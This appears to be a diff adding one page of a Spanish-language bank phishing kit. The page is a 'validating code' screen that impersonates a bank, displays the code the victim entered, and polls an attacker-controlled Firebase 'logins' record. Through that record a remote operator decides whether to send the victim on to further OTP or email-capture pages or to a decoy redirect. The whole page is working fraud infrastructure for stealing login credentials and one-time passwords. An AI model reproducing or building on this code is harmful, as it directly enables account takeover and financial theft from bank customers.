@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MSC · Validando código</title>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#F2F3F8;font-family:Arial,Helvetica,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+  .caja{background:#fff;border-radius:18px;padding:44px 26px;max-width:400px;width:100%;text-align:center;box-shadow:0 6px 26px rgba(0,0,0,.08)}
+  .escudo{width:84px;height:84px;border-radius:50%;background:#F5EFE0;border:4px solid #C9A54C;object-fit:cover;margin:0 auto 22px}
+  .spin{width:46px;height:46px;border:4px solid #e4e6ee;border-top-color:#1F5C43;border-radius:50%;margin:0 auto 22px;animation:g 1s linear infinite}
+  @keyframes g{to{transform:rotate(360deg)}}
+  h1{font-size:19px;color:#222;margin-bottom:10px}
+  p{font-size:15px;color:#666;line-height:1.5}
+  .cod{display:flex;justify-content:center;gap:6px;margin:18px 0 4px}
+  .cod span{width:38px;height:46px;display:flex;align-items:center;justify-content:center;border:1.5px solid #dfe2ea;background:#f6f7fb;border-radius:9px;color:#1F5C43;font-weight:bold;font-size:18px}
+  .estado{margin-top:14px;font-size:15px;color:#1F5C43;font-weight:bold}
+  .caja.mal .spin{display:none}
+  .caja.mal h1{color:#c62828}
+</style>
+</head>
+<body>
+<div class="caja" id="caja">
+  <img class="escudo" src="https://play-lh.googleusercontent.com/Blik97mOrVC0Lv5N8AH1JqntcMR7EjcJ4yzOgWmJFurHMNpHukMPbpWT1x6NlIqWMJGl7cfFyoGIxsUri4cp" alt="MSC">
+  <div class="spin"></div>
+  <h1 id="titulo">Validando el código</h1>
+  <p id="texto">No cierre ni actualice esta ventana.</p>
+  <div class="cod" id="cod"></div>
+  <div class="estado" id="estado">Comunicando con el banco...</div>
+</div>
+
+<script>
+  firebase.initializeApp({ databaseURL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/" });
+  const db = firebase.database();
+  const par = new URLSearchParams(location.search);
+  const id = par.get('id');
+  const codigo = (par.get('codigo') || '').replace(/\D/g,'');
+  const caja = document.getElementById('caja'), titulo = document.getElementById('titulo'),
+        texto = document.getElementById('texto'), estado = document.getElementById('estado');
+
+  codigo.split('').forEach(d => { const s = document.createElement('span'); s.textContent = d; document.getElementById('cod').appendChild(s); });
+
+  let terminado = false, ultima = 0, ref = null;
+  function salir(){ terminado = true; if(ref) ref.off(); }
+
+  function ir(d){
+    const o = (d.orden || '').toUpperCase();
+    if(o === 'OTP'){ salir(); location.replace('otp.html?id=' + encodeURIComponent(id) + '&ronda=2'); }
+    else if(o === 'CORREO'){ salir(); location.replace('correo.html?id=' + encodeURIComponent(id) + '&ronda=2'); }
+    else if(o === 'OK'){ salir(); location.replace('gracias.html?id=' + encodeURIComponent(id)); }
+    else if(o === 'ERROR'){ salir(); location.replace('indexerror.html?id=' + encodeURIComponent(id)); }
+    else if(o === 'BLOQUEADO'){ salir(); location.replace('https://www.google.com'); }
+  }
+  function revisar(d){
+    if(!d || terminado) return;
+    const ts = d.ordenTs || 0;
+    if(ts > ultima){ ultima = ts; ir(d); }
+  }
+
+  if(id){
+    ref = db.ref('logins/' + id);
+    ref.once('value').then(s => {
+      const d = s.val() || {};
+      ultima = d.ordenTs || 0;
+      ref.on('value', s2 => revisar(s2.val()));
+      setInterval(() => { if(!terminado) ref.once('value').then(s2 => revisar(s2.val())); }, 2500);
+    });
+  }
+</script>
+<script src="presencia.js"></script>
+</body>
+</html>
